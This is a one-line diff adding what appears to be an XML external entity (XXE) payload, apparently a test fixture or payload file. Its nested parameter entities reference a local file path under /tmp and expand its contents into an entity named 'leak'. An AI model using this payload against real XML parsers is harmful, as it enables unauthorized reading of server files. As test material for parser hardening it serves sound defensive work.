@@ -1,0 +1,1 @@
+<!ENTITY % f SYSTEM "file:///tmp/"><!ENTITY % e "<!ENTITY leak '%f;'>">%e;
